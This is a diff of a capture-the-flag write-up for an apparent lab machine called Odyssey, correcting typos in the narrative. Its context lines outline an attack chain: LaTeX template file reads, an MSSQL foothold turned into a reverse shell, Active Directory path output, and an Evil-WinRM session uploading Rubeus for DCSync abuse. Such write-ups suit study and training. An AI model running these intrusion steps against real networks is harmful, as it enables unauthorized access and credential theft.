@@ -346,7 +346,7 @@ It works!
 
 ![Web Admin Notice Templates](templatescreen.png){: .align-center }
 
-Browsing as the Administrator, I find a templates section. This catches my eye, as templates can generally be edited and can often be abused to gain access or escellate privileges.
+Browsing as the Administrator, I find a templates section. This catches my eye, as templates can generally be edited and can often be abused to gain access or escalate privileges.
 
 
 ![Template Editor](templateeditor.png){: .align-center }
@@ -354,7 +354,7 @@ Browsing as the Administrator, I find a templates section. This catches my eye, 
 ## User Flag
 The following are the steps I took to obtain the user flag.
 
-I notice the templates use LaTeX. LaTeX is a versitile software system for typestetting documents. It uses a type of markup language and is highly customizable. It also has CVE-2024-29073, which is an arbetrary file read vulnerability. I begin testing various inputs to leverage the vulnerability.
+I notice the templates use LaTeX. LaTeX is a versatile software system for typestetting documents. It uses a type of markup language and is highly customizable. It also has CVE-2024-29073, which is an arbitrary file read vulnerability. I begin testing various inputs to leverage the vulnerability.
 
 
 ```
@@ -701,7 +701,7 @@ NULL
 SQL (ODYSSEY\svc-mssql  dbo@master)>
 
 ```
-Success! I use this vulnerability to give myself a reverse shell on the host. Penelopy is already running.
+Success! I use this vulnerability to give myself a reverse shell on the host. Penelope is already running.
 ```
 ➜  Odyssey python3 - <<'PY'
 import base64
@@ -902,7 +902,8 @@ AD candidate routes: ODYSSEY-DB$ -> DC01$ | engagement-wide
   3. svc-aegis-deploy -> DC01$ [host/policy] via WinRMHostAccessPossible
      Host/policy capability (NOT acquisition of the computer AD identity)
        {'source': 'LDAP security token', 'sid': 'S-1-5-32-580'}
-       {'source': 'effective GPO logon rights', 'allow_sids': ['S-1-1-0', 'S-1-5-11'], 'deny_sids': [], 'allow_policy': {'gpo': Exited WhoIsAD.
+       {'source': 'effective GPO logon rights', 'allow_sids': ['S-1-1-0', 'S-1-5-11'], 'deny_sids': [], 'allow_policy': {'gpo':
+<snip>
 ```
 
 I execute the attack chain.
@@ -1296,7 +1297,7 @@ odyssey\svc-aegis-stream
 ```
 I have RCE as the service account. That account has DCSync rights. I upload Rubeus and try to run it.
 ```
-*Evil-WinRM* PS C:\Users\svc-aegis-deploy\Documents> cmd /c "icacls C:\Users\svc-aegis-deploy\Documents\Rubeus.exe /grant Everone:RX"
+*Evil-WinRM* PS C:\Users\svc-aegis-deploy\Documents> cmd /c "icacls C:\Users\svc-aegis-deploy\Documents\Rubeus.exe /grant Everyone:RX"
 cmd.exe : Everone: No mapping between account names and security IDs was done.
     + CategoryInfo          : NotSpecified: (Everone: No map...y IDs was done.:String) [], RemoteException
     + FullyQualifiedErrorId : NativeCommandError
